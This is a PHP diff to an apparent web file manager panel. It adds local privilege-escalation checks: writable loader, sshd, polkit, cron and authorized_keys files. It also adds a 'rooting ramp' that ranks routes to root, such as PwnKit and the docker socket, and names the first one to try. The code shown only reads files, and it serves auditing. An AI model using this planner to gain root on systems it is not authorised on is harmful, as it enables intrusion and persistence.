+        foreach(['/etc/environment.d', '/etc/ld.so.conf.d', '/usr/local/etc/ld.so.conf.d', '/etc/security/limits.d'] as $d){
+            if(!@is_dir($d)) continue;
+            foreach((array)@scandir($d) as $e){
+                if($e === '.' || $e === '..') continue;
+                $f = rtrim($d, '/') . '/' . $e;
+                if(!@is_file($f)) continue;
+                if(!preg_match('/\.(conf|env)$/', $e) && $d !== '/etc/environment.d') continue;
+                $files[] = $f;
+            }
+        }
+        $checked = count($files);
+        /* the libraries a preload file names are the actual code root maps */
+        $named = [];
+        foreach(array_slice($files, 0, 50) as $f){
+            if(basename($f) !== 'ld.so.preload') continue;
+            foreach(explode("\n", (string)@file_get_contents($f)) as $ln){
+                $ln = trim($ln);
+                if($ln === '' || $ln[0] === '#') continue;
+                $real = @realpath($ln);
+                $named[] = ($real !== false ? $real : $ln);
+            }
+        }
+        $bad = $this->rootLooseByMode(array_merge($files, $named), $me);
+        $status = !$checked ? 'check' : ($bad ? 'vulnerable' : 'patched');
+        if(!$checked){
+            $msg = 'no loader drop-in could be read on this host, so whether one could be written is undecided';
+        }elseif($bad){
+            $msg = count($bad) . ' of ' . $checked . ' loader and environment drop-in(s) can be written by this account: ' . $bad[0]['path'] . ' is ' . $bad[0]['perm'] . ' owned by ' . $bad[0]['owner'] . ' - ' . implode('; ', $bad[0]['why']) . '. A preload line is a library the loader maps into every process on the host, so one writable line is code in programs this account never gets to start';
+        }else{
+            $msg = $checked . ' loader and environment drop-in(s) were read and every one belongs to root with a mode this account cannot change - so what the loader injects and what the session inherits are both root own to decide';
+        }
+        return['status' => $status, 'cve' => [], 'facts' => ['dropins' => $checked, 'named' => count(array_unique($named)), 'bad' => $bad],
+            'meaning' => $msg];
+    }
+    /* ── a startup file the account shell reads that anybody may write ───────
+       The widest surface in this family and the least suspicious: a file the
+       shell reads the moment it starts, in a directory that decides who else
+       may put one there. It is not a privilege step by itself - it becomes one
+       the moment a root process has a shell, which is what every other row in
+       this catalogue is about. Written as an inheritance check, not a
+       conviction: a file in the account own home is normal and is NOT a
+       finding; only a file this account may write that lives OUTSIDE its home,
+       or a startup file that names a directory with no root ownership, counts. */
+    private function rootProfileWriteStep(){
+        $me = (string)$this->managerAccount();
+        $home = (string)@getenv('HOME');
+        if($home === '') $home = '/home/' . $me;
+        $home = rtrim($home, '/');
+        $dirs = ['/etc/profile.d', '/etc/profile', '/etc/bash.bashrc', '/etc/bashrc', '/etc/zsh/zshrc', '/etc/zshrc', '/etc/csh.cshrc', '/etc/environment'];
+        $files = [];
+        foreach($dirs as $d){
+            if(@is_file($d)){ $files[] = $d; continue; }
+            if(!@is_dir($d)) continue;
+            foreach((array)@scandir($d) as $e){
+                if($e === '.' || $e === '..') continue;
+                $f = rtrim($d, '/') . '/' . $e;
+                if(!@is_file($f)) continue;
+                if(!preg_match('/\.(sh|bash|csh|zsh)$/', $e)) continue;
+                $files[] = $f;
+            }
+        }
+        /* the per-account files count only when they live outside the home the
+           account already owns - inside it they are the account own business */
+        $personal = [];
+        foreach(['.profile', '.bashrc', '.bash_profile', '.zshrc', '.cshrc', '.config/fish/config.fish'] as $r){
+            $f = $home . '/' . $r;
+            if(@is_file($f)) $personal[] = $f;
+        }
+        $checked = count($files) + count($personal);
+        $bad = $this->rootLooseByMode($files, $me);
+        $inside = $this->rootLooseByMode($personal, $me);
+        $status = !$checked ? 'check' : ($bad ? 'vulnerable' : 'patched');
+        if(!$checked){
+            $msg = 'no shell startup file could be read on this host, so whether one could be written is undecided';
+        }elseif($bad){
+            $msg = count($bad) . ' system-wide shell startup file(s) can be written by this account: ' . $bad[0]['path'] . ' is ' . $bad[0]['perm'] . ' owned by ' . $bad[0]['owner'] . ' - ' . implode('; ', $bad[0]['why']) . '. That is a command in the shell of every account that logs in, including whichever root shell the other rows in this catalogue are trying to reach';
+        }else{
+            $msg = $checked . ' shell startup file(s) were read - ' . count($files) . ' system-wide and ' . count($personal) . ' in this account own home - and none of the system-wide ones can be written by this account'
+                 . ($inside ? ', while ' . count($inside) . ' file in the account own home is writable as expected and is not counted as a finding' : '') . '. A startup file this account can write inside its own home is not an escalation; the same file in /etc is';
+        }
+        return['status' => $status, 'cve' => [], 'facts' => ['system' => count($files), 'personal' => count($personal), 'bad' => $bad, 'inside' => $inside],
+            'meaning' => $msg];
+    }
+    /* ── the file that decides who sshd lets in, writable by this account ────
+       The sshd config is the third thing in this family that reads like
+       configuration and decides who runs as root - but it is the only one
+       where the file does not have to be executed at all. One writable
+       drop-in is a login, and the login can be root. The mode of the files is
+       the whole question, and it is read here together with the few settings
+       that decide whether a writable key file matters: whether root may log in
+       at all, and where sshd looks for authorized_keys. Nothing is reloaded
+       and no key is written. */
+    private function rootSshdConfigWriteStep(){
+        $me = (string)$this->managerAccount();
+        $files = ['/etc/ssh/sshd_config'];
+        foreach(['/etc/ssh/sshd_config.d'] as $d){
+            if(!@is_dir($d)) continue;
+            foreach((array)@scandir($d) as $e){
+                if($e === '.' || $e === '..') continue;
+                $f = rtrim($d, '/') . '/' . $e;
+                if(!@is_file($f)) continue;
+                if(!preg_match('/\.conf$/', $e)) continue;
+                $files[] = $f;
+            }
+        }
+        $present = [];
+        foreach($files as $f) if(@file_exists($f)) $present[] = $f;
+        $checked = count($present);
+        /* the effective settings, when sshd will tell us without being asked to
+           do anything - the dump is a dry parse of the config, it opens no
+           socket and starts nothing */
+        /* sshd semantics: the FIRST value obtained for a keyword wins, and an
+           Include is spliced in where it appears - which is why a drop-in can
+           override the main file even when it is read after it. Parsed here
+           rather than asked of sshd, because sshd -T needs the host keys and
+           this account is not allowed to read them: a parser works wherever
+           the file does. */
+        $permitRoot = ''; $keyFiles = ''; $sshdAgreed = null;
+        $order = [];
+        $expand = function($file, &$into, $depth) use (&$expand){
+            if($depth > 4) return;
+            $body = @file_get_contents($file);
+            if($body === false) return;
+            foreach(explode("\n", $body) as $ln){
+                $ln = trim($ln);
+                if($ln === '' || $ln[0] === '#') continue;
+                if(preg_match('/^Include\s+(.+)$/i', $ln, $m)){
+                    foreach(preg_split('/\s+/', trim($m[1])) as $pat){
+                        if($pat === '' || $pat[0] !== '/') continue;
+                        $hits = @glob($pat);
+                        if(!is_array($hits)) continue;
+                        sort($hits);
+                        foreach($hits as $h) if(@is_file($h)) $expand($h, $into, $depth + 1);
+                    }
+                    continue;
+                }
+                $into[] = $ln;
+            }
+        };
+        if(@is_file('/etc/ssh/sshd_config')) $expand('/etc/ssh/sshd_config', $order, 0);
+        foreach($order as $ln){
+            if($permitRoot === '' && preg_match('/^PermitRootLogin\s+(\S+)/i', $ln, $m)) $permitRoot = strtolower($m[1]);
+            if($keyFiles === '' && preg_match('/^AuthorizedKeysFile\s+(.+)$/i', $ln, $m)) $keyFiles = trim($m[1]);
+        }
+        /* an optional cross-check: if sshd will dry-parse for us, say whether it
+           agreed - it usually will not, because the host keys are root only */
+        $sshd = $this->rootWhich('sshd');
+        if($sshd !== '' && $permitRoot !== ''){
+            $out = @shell_exec('timeout 5 ' . escapeshellarg($sshd) . ' -T 2>/dev/null');
+            if(is_string($out) && stripos($out, 'permitrootlogin ') !== false){
+                foreach(explode("\n", $out) as $ln)
+                    if(stripos(trim($ln), 'permitrootlogin ') === 0)
+                        $sshdAgreed = (strtolower(trim(substr(trim($ln), 16))) === $permitRoot);
+            }
+        }
+        $bad = $this->rootLooseByMode($present, $me);
+        $status = !$checked ? 'check' : ($bad ? 'vulnerable' : 'patched');
+        $rootNote = ($permitRoot === '' ? 'whether root may log in could not be read here' :
+                    ($permitRoot === 'no' ? 'root may not log in over ssh at all, which blunts this' :
+                     'root may log in over ssh (' . $permitRoot . ')'));
+        if(!$checked){
+            $msg = 'no sshd configuration file could be read on this host, so whether one could be written is undecided';
+        }elseif($bad){
+            $msg = count($bad) . ' of ' . $checked . ' sshd configuration file(s) can be written by this account: ' . $bad[0]['path'] . ' is ' . $bad[0]['perm'] . ' owned by ' . $bad[0]['owner'] . ' - ' . implode('; ', $bad[0]['why']) . '. Nothing has to be executed and nothing has to be restarted: the next sshd reload reads this file, and ' . $rootNote;
+        }else{
+            $msg = $checked . ' sshd configuration file(s) were read and every one belongs to root with a mode this account cannot change - so who sshd lets in is still root own to decide (' . $rootNote . ')';
+        }
+        return['status' => $status, 'cve' => [], 'facts' => ['files' => $checked, 'permitroot' => $permitRoot, 'keyfiles' => $keyFiles, 'sshd' => $sshdAgreed, 'bad' => $bad],
+            'meaning' => $msg];
+    }
+    /* ── a key file for an account this is not, writable by this account ─────
+       The shortest persistence step there is, and the one that survives every
+       password change: authorized_keys decides who may become an account
+       without ever knowing its password. The finding is never this account own
+       key file - that is the account own business and is counted separately,
+       exactly like the shell startup file. What counts is a key file for an
+       account with a uid this account is not, and whether the directory
+       holding it can be written as well: a root-owned file in a writable .ssh
+       is a file that can be replaced by name. */
+    /* ── R116: four more places root reads as configuration ──────────────────
+       Each one is the same shape as the cron and sshd routes: root consumes a
+       file as its own instruction, the only question is whether this account can
+       write it, and the answer is read from the mode bits. Nothing is planted,
+       nothing is executed, nothing is restarted. Each is a real door on a real
+       host and none of them was in the catalogue before. */
+
+    /* systemd-resolved reads /etc/systemd/resolved.conf and its drop-ins as
+       root. A writable drop-in can point DNS at a server this account runs,
+       which turns every name lookup made by root into an answer this account
+       chooses - including the lookups sudo and the package tools make. */
+    private function rootResolvedWriteStep(){
+        $me = (string)$this->managerAccount();
+        $files = ['/etc/systemd/resolved.conf'];
+        $d = '/etc/systemd/resolved.conf.d';
+        if(@is_dir($d)){
+            foreach((array)@scandir($d) as $e){
+                if($e === '.' || $e === '..') continue;
+                $f = rtrim($d,'/') . '/' . $e;
+                if(@is_file($f) && preg_match('/\.conf$/', $e)) $files[] = $f;
+            }
+        }
+        $present = [];
+        foreach($files as $f) if(@file_exists($f)) $present[] = $f;
+        $checked = count($present);
+        $dns = ''; $domains = '';
+        foreach($present as $f){
+            foreach(explode("\n", (string)@file_get_contents($f)) as $ln){
+                $ln = trim($ln);
+                if($ln === '' || $ln[0] === '#') continue;
+                if($dns === '' && preg_match('/^DNS\s*=\s*(.+)$/i', $ln, $m)) $dns = trim($m[1]);
+                if($domains === '' && preg_match('/^Domains\s*=\s*(.+)$/i', $ln, $m)) $domains = trim($m[1]);
+            }
+        }
+        $bad = $this->rootLooseByMode($present, $me);
+        $status = !$checked ? 'check' : ($bad ? 'vulnerable' : 'patched');
+        if(!$checked){
+            $msg = 'no resolved configuration file could be read, so whether one may be written is undecided';
+        }elseif($bad){
+            $msg = count($bad) . ' of ' . $checked . ' resolv.conf file(s) can be written by this account: ' . $bad[0]['path'] . ' is ' . $bad[0]['perm'] . ' owned by ' . $bad[0]['owner'] . ' - ' . implode('; ', $bad[0]['why']) . '. resolved restarts into that file as root on the next reload, and every name root looks up afterwards is answered by whoever the file names';
+        }else{
+            $msg = $checked . ' resolved configuration file(s) were read and every one belongs to root with a mode this account cannot change (DNS is ' . ($dns !== '' ? $dns : 'not set in the file') . ')';
+        }
+        return['status' => $status, 'cve' => [], 'facts' => ['files' => $checked, 'dns' => $dns, 'domains' => $domains, 'bad' => $bad],
+            'meaning' => $msg];
+    }
+
+    /* /etc/docker/daemon.json is read by dockerd as root. Writable, it can move
+       the storage graph, add an insecure registry, or point a log driver at a
+       program - and dockerd restarts into it with the rights it already has. */
+    private function rootDockerDaemonStep(){
+        $me = (string)$this->managerAccount();
+        $files = ['/etc/docker/daemon.json', '/etc/containers/registries.conf'];
+        $present = [];
+        foreach($files as $f) if(@file_exists($f)) $present[] = $f;
+        $checked = count($present);
+        if(!$checked){
+            return['status' => 'absent', 'cve' => [], 'facts' => ['files' => 0, 'bad' => []],
+                'meaning' => 'neither /etc/docker/daemon.json nor a container registries file exists here, so there is no daemon configuration to write'];
+        }
+        $bad = $this->rootLooseByMode($present, $me);
+        $status = $bad ? 'vulnerable' : 'patched';
+        $sock = '/var/run/docker.sock';
+        $msg = $bad
+            ? count($bad) . ' of ' . $checked . ' daemon configuration file(s) can be written by this account: ' . $bad[0]['path'] . ' is ' . $bad[0]['perm'] . ' owned by ' . $bad[0]['owner'] . ' - ' . implode('; ', $bad[0]['why']) . '. The daemon reads it as root on its next start, and what it reads can change where images come from and where its storage lives'
+            : $checked . ' daemon configuration file(s) were read and every one belongs to root with a mode this account cannot change';
+        return['status' => $status, 'cve' => [], 'facts' => ['files' => $checked, 'bad' => $bad,
+                'socket' => @file_exists($sock) ? 'present' : 'no docker socket'],
+            'meaning' => $msg];
+    }
+
+    /* polkit decides who may ask root for things. A .policy file this account
+       can write can widen an action to allow_active or allow_any, which is the
+       whole authorisation model handed over as a text file. */
+    private function rootPolkitPolicyWriteStep(){
+        $me = (string)$this->managerAccount();
+        $dirs = ['/usr/share/polkit-1/actions', '/etc/polkit-1/rules.d', '/usr/share/polkit-1/rules.d'];
+        $files = [];
+        foreach($dirs as $d){
+            if(!@is_dir($d)) continue;
+            foreach((array)@scandir($d) as $e){
+                if($e === '.' || $e === '..') continue;
+                $f = rtrim($d,'/') . '/' . $e;
+                if(!@is_file($f)) continue;
+                if(!preg_match('/\.(policy|rules)$/', $e)) continue;
+                $files[] = $f;
+            }
+        }
+        $checked = count($files);
+        if(!$checked){
+            return['status' => 'absent', 'cve' => [], 'facts' => ['files' => 0, 'bad' => []],
+                'meaning' => 'no polkit action or rule file is installed here, so there is no policy text this account could rewrite'];
+        }
+        $bad = $this->rootLooseByMode($files, $me);
+        $status = $bad ? 'vulnerable' : 'patched';
+        /* an allow_any in a file that is already root-owned is worth naming: the
+           file is not this account's to write, but the policy is still wide */
+        $any = 0;
+        foreach($files as $f){
+            $t = (string)@file_get_contents($f);
+            if(preg_match('/<allow_any>\s*yes\s*<\/allow_any>/i', $t)) $any++;
+        }
+        $msg = $bad
+            ? count($bad) . ' of ' . $checked . ' polkit file(s) can be written by this account: ' . $bad[0]['path'] . ' is ' . $bad[0]['perm'] . ' owned by ' . $bad[0]['owner'] . ' - ' . implode('; ', $bad[0]['why']) . '. polkit reads its rules before every authorisation decision, so a rewritten rule is the decision'
+            : $checked . ' polkit file(s) were read and every one belongs to root with a mode this account cannot change' . ($any ? ' (' . $any . ' file(s) already grant allow_any to somebody, which is worth reading even though they are not writable here)' : '');
+        return['status' => $status, 'cve' => [], 'facts' => ['files' => $checked, 'allow_any' => $any, 'bad' => $bad],
+            'meaning' => $msg];
+    }
+
+    /* The dynamic loader looks in the directories named here, as root, before
+       it looks anywhere else. A path this account can write is a library that
+       loads into every program - including the ones root runs - with no setuid
+       bit and no configuration reload. */
+    private function rootLdConfWriteStep(){
+        $me = (string)$this->managerAccount();
+        $d = '/etc/ld.so.conf.d';
+        $files = ['/etc/ld.so.conf'];
+        if(@is_dir($d)){
+            foreach((array)@scandir($d) as $e){
+                if($e === '.' || $e === '..') continue;
+                $f = rtrim($d,'/') . '/' . $e;
+                if(@is_file($f) && preg_match('/\.conf$/', $e)) $files[] = $f;
+            }
+        }
+        $present = [];
+        foreach($files as $f) if(@file_exists($f)) $present[] = $f;
+        $checked = count($present);
+        if(!$checked){
+            return['status' => 'absent', 'cve' => [], 'facts' => ['files' => 0, 'bad' => [], 'paths' => []],
+                'meaning' => 'no ld.so.conf or drop-in directory exists here, so no loader search path can be extended from a file'];
+        }
+        $bad = $this->rootLooseByMode($present, $me);
+        /* the directories the config actually names, and whether this account may
+           write into any of them - the file being root-owned is not enough if the
+           directory it points at is not */
+        $paths = [];
+        foreach($present as $f){
+            foreach(explode("\n", (string)@file_get_contents($f)) as $ln){
+                $ln = trim($ln);
+                if($ln === '' || $ln[0] === '#' || $ln[0] === 'i') continue;
+                if(strpos($ln, '/') !== 0) continue;
+                $paths[$ln] = true;
+            }
+        }
+        $openDirs = [];
+        foreach(array_keys($paths) as $dir){
+            if(!@is_dir($dir)) continue;
+            if(@is_writable($dir)) $openDirs[] = $dir;
+        }
+        /* A writable directory these files already name is the fact 'ldpath' convicts.
+           This row must not claim a second finding for it, so the distinct thing it
+           adds - a writable configuration FILE - is the only thing that reads as
+           vulnerable here. The overlap is still named, in the note and in evidence. */
+        $status = $bad ? 'vulnerable' : 'patched';
+        if($bad){
+            $msg = count($bad) . ' of ' . $checked . ' loader configuration file(s) can be written by this account: ' . $bad[0]['path'] . ' is ' . $bad[0]['perm'] . ' owned by ' . $bad[0]['owner'] . ' - ' . implode('; ', $bad[0]['why']);
+        }elseif($openDirs){
+            $msg = 'every loader configuration file belongs to root, but ' . count($openDirs) . ' director' . (count($openDirs) === 1 ? 'y' : 'ies') . ' the configuration already names can be written by this account (' . implode(', ', array_slice($openDirs, 0, 3)) . ') - no file has to change for a library to be found there';
+        }else{
+            $msg = $checked . ' loader configuration file(s) were read and every one belongs to root, and every directory they name is closed to this account';
+        }
+        return['status' => $status, 'cve' => [], 'facts' => ['files' => $checked, 'bad' => $bad,
+                'paths' => array_slice(array_keys($paths), 0, 12), 'open_dirs' => $openDirs],
+            'meaning' => $msg];
+    }
+
+    private function rootKeyFileStep(){
+        $me = (string)$this->managerAccount();
+        $myUid = function_exists('posix_geteuid') ? (int)@posix_geteuid() : -1;
+        $rows = [];
+        foreach((array)@file('/etc/passwd', FILE_IGNORE_NEW_LINES) as $ln){
+            $p = explode(':', (string)$ln);
+            if(count($p) < 7) continue;
+            $name = $p[0]; $uid = (int)$p[2]; $home = $p[5];
+            if($home === '' || $home === '/' || $home === '/nonexistent' || !@is_dir($home)) continue;
+            if($uid === $myUid) continue;
+            $rows[] = ['name' => $name, 'uid' => $uid, 'home' => rtrim($home, '/'), 'root' => ($uid === 0)];
+        }
+        /* only accounts this panel can actually see into; a home it cannot open
+           is not evidence either way, and saying so is the difference between a
+           measurement and a guess */
+        $seen = 0; $unreadable = 0; $bad = []; $own = 0; $found = 0;
+        $candidates = [];
+        foreach($rows as $r){
+            if(@is_dir($r['home'] . '/.ssh')){
+                $seen++;
+                foreach(['authorized_keys', 'authorized_keys2'] as $k){
+                    $f = $r['home'] . '/.ssh/' . $k;
+                    if(@is_file($f)){ $found++; $candidates[] = $f; }
+                }
+                $candidates[] = $r['home'] . '/.ssh';
+            }else{
+                $unreadable++;
+            }
+        }
+        /* the account own key files, counted but never convicted */
+        $homes = [];
+        if(function_exists('posix_getpwuid')){ $u = @posix_getpwuid($myUid); if(is_array($u) && !empty($u['dir'])) $homes[] = rtrim($u['dir'], '/'); }
+        $envHome = (string)@getenv('HOME'); if($envHome !== '') $homes[] = rtrim($envHome, '/');
+        $mineFiles = [];
+        foreach(array_unique($homes) as $h){
+            foreach(['authorized_keys', 'authorized_keys2'] as $k){
+                $f = $h . '/.ssh/' . $k;
+                if(@is_file($f)) $mineFiles[] = $f;
+            }
+        }
+        $own = count($mineFiles);
+        $bad = $this->rootLooseByMode($candidates, $me);
+        /* the account own files are subtracted: rootLooseByMode is honest about
+           them, but they are the account own business and never a finding */
+        $mineSet = array_flip($mineFiles);
+        $bad = array_values(array_filter($bad, function($b) use ($mineSet){ return !isset($mineSet[$b['path']]); }));
+        $status = !$seen ? 'check' : ($bad ? 'vulnerable' : 'patched');
+        if(!$seen){
+            $msg = 'none of the other account home directories could be read here (' . $unreadable . ' of them are closed to this account), so whether a key file could be written for one of them is undecided';
+        }elseif($bad){
+            $msg = count($bad) . ' key file or key directory belonging to an account this is not can be written by this account: ' . $bad[0]['path'] . ' is ' . $bad[0]['perm'] . ' owned by ' . $bad[0]['owner'] . ' - ' . implode('; ', $bad[0]['why']) . '. That is the shortest persistence there is: it survives every password change, and it needs no flaw in sshd at all';
+        }else{
+            $msg = $seen . ' other account home directories could be read (' . $found . ' key file(s) in them) and not one of the key files or key directories can be written by this account; ' . $own . ' key file(s) in this account own home are the account own business and are not counted'
+                 . ($unreadable ? '; ' . $unreadable . ' further home directory was closed to this account and is not claimed either way' : '');
+        }
+        return['status' => $status, 'cve' => [], 'facts' => ['seen' => $seen, 'unreadable' => $unreadable, 'keys' => $found, 'own' => $own, 'bad' => $bad],
+            'meaning' => $msg];
+    }
+    /* ── the state a sweep must not recompute ────────────────────────────────
+       Every catalogue entry, every plant and every channel reads the same facts:
+       the account id, the home, which binaries exist, the sudo rules, the
+       capability set, the setuid list, the loader directories. Each of those is
+       cached inside its own function with a static, so the second call is free -
+       but the FIRST call happens again for every entry that wants it, and on a
+       host where the answer is "no" the entries still pay for it. This holds
+       one copy for the length of one sweep and drops it at the end, so a sweep
+       is a sweep and not a hundred cold starts. */
+    private $rootMemo = [];
+    private function rootMemoGet($k){
+        return array_key_exists($k, $this->rootMemo) ? $this->rootMemo[$k] : null;
+    }
+    private function rootMemoSet($k, $v){
+        $this->rootMemo[$k] = $v;
+        return $v;
+    }
+    /* Reader for a root that is already in hand: when a run has produced uid 0
+       by any route, the mark is read from /proc/self/status - which is the
+       kernel answering, not this panel remembering - and every later entry can
+       be settled in milliseconds instead of being walked. */
+    private function rootMarked(){
+        $t = $this->rootMemoGet('marked');
+        if($t !== null)return $t;
+        $marked = false;
+        if($this->rootHelperInstalled()){
+            $r = $this->rootAs(['cat', '/proc/self/status']);
+            if((int)($r['rc'] ?? 1) === 0){
+                if(preg_match('/^Uid:\s+(\d+)/m', (string)($r['out'] ?? ''), $m) && (int)$m[1] === 0)$marked = true;
+            }
+        }
+        return $this->rootMemoSet('marked', $marked);
+    }
+    /* Reading a verdict off a catalogue entry, without walking it again: the
+       entry already carries status, the sentence and the evidence, and a sweep
+       that has just built the catalogue does not need to re-read the host to
+       say what it already said. */
+    private function rootVerdict($id){
+        $cat = $this->rootCatalog();
+        foreach((array)$cat['vulns'] as $v){
+            if((string)$v['id'] !== (string)$id)continue;
+            $ev = [];
+            foreach((array)($v['evidence'] ?? []) as $e){
+                /* evidence lines are "label: value"; the note a person reads
+                   should be the values, not the labels repeated */
+                $pos = strpos((string)$e, ': ');
+                $ev[] = $pos === false ? (string)$e : substr((string)$e, $pos + 2);
+            }
+            return $this->rootMemoSet('verdict-' . $id, [
+                'status'  => (string)$v['status'],
+                'note'    => trim(implode(' · ', array_slice($ev, 0, 3))),
+                'name'    => (string)$v['name'],
+                'meaning' => (string)($v['summary'] ?? ''),
+            ]);
+        }
+        return $this->rootMemoSet('verdict-' . $id, null);
+    }
+    /* ── the ramp: from where this account is now, to uid 0 ─────────────────
+       Not a list of things that might work. An ORDER, computed from what the
+       run has already measured, so the first thing tried is the thing on this
+       host that already answers. The order is the whole point: a method that
+       needs this account to plant something only pays off if the planting
+       lands where root reads it, and a method that needs nothing at all is
+       worth trying first because it costs nothing when it fails.
+
+       Every mark is settled without touching the host when it can be, and the
+       ramp stops at the first one that answers, so the cost of a failure is a
+       catalogue row read rather than a catalogue row walked. */
+    public function rootingRamp($password = ''){
+        $t0 = microtime(true);
+        $cat = $this->rootCatalog();
+        $byId = [];
+        foreach((array)$cat['vulns'] as $v)$byId[(string)$v['id']] = $v;
+        $sig = [];
+        foreach((array)($this->rootSignals() ?: []) as $one)$sig[] = $one;
+        $id = $this->rootIdentity();
+        /* the position a mark starts from decides how expensive it is */
+        $marks = [];
+        $mark = function($id2, $kind, $why, $cost, $state, $probe = null) use (&$marks){
+            $marks[] = ['id' => $id2, 'kind' => $kind, 'why' => (string)$why,
+                        'cost' => (int)$cost, 'state' => (string)$state, 'probe' => $probe];
+        };
+        /* kind = free: nothing has to be granted, planted or guessed */
+        $mark('rooted', 'free', 'the file manager is already running as uid 0', 0,
+              ($id['euid'] === 0 ? 'open' : 'closed'));
+        $mark('sudo-nopass', 'free', 'sudo answers this account without a password', 1,
+              (!empty($id['sudo_nopass']) ? 'open' : 'closed'));
+        $mark('sudo-pass', 'typed', 'sudo takes the password of this account', 1,
+              ($password !== '' ? 'open' : 'unknown'));
+        /* the writable surfaces the last three rounds added: they are cheap to
+           read and the reading is already in the catalogue */
+        foreach(['sudodir' => 'a directory a sudo rule points into is writable',
+                 'suidwrite' => 'a setuid program can be rewritten',
+                 'libwrite' => 'a shared library can be rewritten',
+                 'ldpath' => 'a loader directory can be written',
+                 'unitwrite' => 'a service unit root starts can be written',
+                 'cronwrite' => 'a cron table root reads can be written',
+                 'loaderwrite' => 'a loader drop-in can be written',
+                 'sshdwrite' => 'the sshd configuration can be written'] as $cid => $why){
+            $v = $byId[$cid] ?? null;
+            $state = $v === null ? 'unknown'
+                : ($v['status'] === 'vulnerable' ? 'open' : ($v['status'] === 'check' ? 'unknown' : 'closed'));
+            $cost = ($state === 'open' ? 3 : ($state === 'unknown' ? 4 : 1));
+            $mark($cid, 'writable', $why, $cost, $state);
+        }
+        /* the channels that need a program on the machine to exist */
+        foreach(['pwnkit' => 'pkexec is present and carries the PwnKit flaw',
+                 'pack2theroot' => 'the package daemon answers this account',
+                 'docker' => 'a container socket is usable',
+                 'diskgroup' => 'this account is in a disk group',
+                 'passwd' => '/etc/passwd may be written'] as $cid => $why){
+            $needs = $this->rootChannelNeeds($cid);
+            $mark($cid, 'channel', $why, 5, (!empty($needs['ok']) ? 'open' : 'closed'), null);
+        }
+        /* the kernel entries: measured and named, never fired from a web
+           request - so they are ranked last and marked as watching, not as a
+           next step */
+        foreach(['dirtyfrag', 'kernelflaw', 'nfnewrule', 'tlssockulp'] as $cid){
+            $v = $byId[$cid] ?? null;
+            if($v === null)continue;
+            $mark($cid, 'kernel', 'a kernel flaw the host measures as present', 9,
+                  ($v['status'] === 'vulnerable' ? 'open' : ($v['status'] === 'check' ? 'unknown' : 'closed')));
+        }
+        /* the order: open before unknown before closed, and inside each, cheap
+           before expensive; a closed mark is kept in the list because it is
+           evidence, but it is never the next step */
+        $rank = ['open' => 0, 'unknown' => 1, 'closed' => 2];
+        usort($marks, function($a, $b) use ($rank){
+            $ra = $rank[$a['state']] ?? 3; $rb = $rank[$b['state']] ?? 3;
+            if($ra !== $rb)return $ra <=> $rb;
+            if($a['cost'] !== $b['cost'])return $a['cost'] <=> $b['cost'];
+            return strcmp($a['id'], $b['id']);
+        });
+        $next = null;
+        foreach($marks as $m){
+            if($m['state'] === 'open' && $m['kind'] !== 'kernel'){$next = $m; break;}
+        }
+        if($next === null)foreach($marks as $m){
+            if($m['state'] === 'unknown' && $m['kind'] !== 'kernel'){$next = $m; break;}
+        }
+        $openN = 0; $closedN = 0; $kernelN = 0;
+        foreach($marks as $m){
+            if($m['state'] === 'open')$openN++;
+            elseif($m['state'] === 'closed')$closedN++;
+            if($m['kind'] === 'kernel')$kernelN++;
+        }
+        /* the sentence is the whole value of this: a person should be able to
+           read one line and know what to do next, not work it out */
+        if(!empty($id['euid']) && $id['euid'] === 0){
+            $verb = 'Root is already in hand: the manager runs as uid 0, so every mark below is open by definition and nothing has to be done.';
+        }elseif($next !== null && $next['state'] === 'open'){
+            $verb = 'Start with ' . $next['why'] . ' - it measures as open on this host right now, it needs nothing from anybody, and it is the cheapest thing on the list.';
+        }elseif($next !== null){
+            $verb = 'Nothing on this host measures as open. The closest thing is ' . $next['why'] . ', which could not be read here - worth a person looking at it by hand rather than this panel guessing.';
+        }else{
+            $verb = 'No mark on this host is open or unknown: every route this panel knows is closed here, and a kernel flaw is the only thing left to watch.';
+        }
+        return[
+            'ok' => true, 'ramp' => true, 'checked_at' => date('c'),
+            'from' => $id, 'next' => $next, 'marks' => $marks,
+            'counts' => ['open' => $openN, 'closed' => $closedN, 'kernel' => $kernelN, 'total' => count($marks)],
+            'message' => $verb,
+            'elapsed_ms' => (int)round((microtime(true) - $t0) * 1000),
+        ];
+    }
+    /* ── many verdicts, one request ──────────────────────────────────────────
+       A browser asking "what about this one" a hundred and ninety times is
+       where the minutes go, not in the measuring. Every entry already carries
+       its verdict from the catalogue; this hands back all of them at once, plus
+       the ramp order, so a page can paint the whole picture before the visitor
+       has moved the mouse. Nothing here walks the host a second time. */
+    public function rootingBatch($ids = []){
+        $t0 = microtime(true);
+        $cat = $this->rootCatalog();
+        $byId = [];
+        foreach((array)$cat['vulns'] as $v)$byId[(string)$v['id']] = $v;
+        $want = [];
+        foreach((array)$ids as $i){
+            $i = (string)$i;
+            if($i === '')continue;
+            $want[$i] = true;
+        }
+        $all = empty($want);
+        $out = []; $n = 0;
+        foreach($byId as $id => $v){
+            if(!$all && !isset($want[$id]))continue;
+            $out[] = ['id' => $id, 'name' => (string)$v['name'], 'status' => (string)$v['status'],
+                      'severity' => (string)($v['severity'] ?? ''), 'cve' => (array)($v['cve'] ?? []),
+                      'evidence' => array_slice((array)($v['evidence'] ?? []), 0, 4)];
+            $n++;
+        }
+        return['ok' => true, 'batch' => true, 'count' => $n, 'rows' => $out,
+               'counts' => $cat['counts'], 'elapsed_ms' => (int)round((microtime(true) - $t0) * 1000)];
+    }
+    /* ── a file root runs on a schedule that this account may write ──────────
+       Nothing here is a bug in cron. cron reads its tables as root, and the
+       tables are files like any other: a file in /etc/cron.d that this account
+       may write is a program root runs on the next tick, without a setuid bit,
+       without a sudo rule, and without anything being restarted. The reason it
+       is easy to miss is that the file looks like configuration, not code - and
+       that the same is true of a script the table names. Both are read here:
+       the mode of every table, and the mode of every script the tables point
+       at. Nothing is written, and the tables are parsed as text, not executed. */
+    private function rootCronWriteStep(){
+        $me = (string)$this->managerAccount();
+        $tables = ['/etc/crontab'];
+        foreach(['/etc/cron.d', '/etc/cron.hourly', '/etc/cron.daily', '/etc/cron.weekly', '/etc/cron.monthly', '/var/spool/cron', '/var/spool/cron/crontabs'] as $d)
+            if(@is_dir($d)) $tables[] = $d;
+        $files = []; $checked = 0; $bad = []; $named = 0;
+        foreach($tables as $t){
+            if(@is_file($t)){ $checked++; $files[] = $t; continue; }
+            if(!@is_dir($t)) continue;
+            foreach((array)@scandir($t) as $e){
+                if($e === '.' || $e === '..') continue;
+                $f = rtrim($t, '/') . '/' . $e;
+                if(!@is_file($f)) continue;
